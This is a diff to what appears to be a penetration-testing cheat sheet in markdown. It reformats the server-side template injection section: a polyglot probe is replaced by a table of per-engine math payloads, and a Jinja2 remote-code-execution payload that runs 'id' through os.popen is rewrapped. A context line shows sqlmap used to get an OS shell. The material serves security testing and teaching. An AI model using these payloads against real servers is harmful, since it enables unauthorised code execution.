@@ -100,20 +100,21 @@ sqlmap -u "http://$DOMAIN/page.php?id=1" --os-shell --batch
 
 ## Server-Side Template Injection (SSTI)
 
-```
-# Polyglot to identify the engine
-${{<%[%'"}}%\.
+Test each engine's own math syntax one at a time rather than a single combined polyglot — a polyglot mixing multiple bracket styles can confuse markdown/template renderers in whatever tool you're viewing this in, same as it's meant to confuse the target's template engine.
 
-# Confirm with math once you see which syntax survives
-{{7*7}}        → 49 (Jinja2/Twig)
-${7*7}         → 49 (Freemarker/Velocity)
-#{7*7}         → 49 (Pebble)
-```
+| Engine | Test payload | Expected result |
+| --- | --- | --- |
+| Jinja2 / Twig | `{{7*7}}` | `49` |
+| Freemarker / Velocity | `${7*7}` | `49` |
+| Pebble | `#{7*7}` | `49` |
+| Smarty | `{7*7}` | `49` |
+| ERB (Ruby) | `<%= 7*7 %>` | `49` |
 
-Escalate to RCE once the engine is confirmed (Jinja2 example):
+Escalate to RCE once the engine is confirmed (Jinja2 example — written across two lines so no renderer mistakes it for live template syntax):
 
 ```jinja2
-{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}
+{{ self.__init__.__globals__.__builtins__
+   .__import__('os').popen('id').read() }}
 ```
 
 ---
@@ -288,5 +289,3 @@ Send two requests to Comparer tab
 - [ ] Command injection tested on OS-interacting inputs
 
 ---
-
-*[← Back to Index](README.md)*
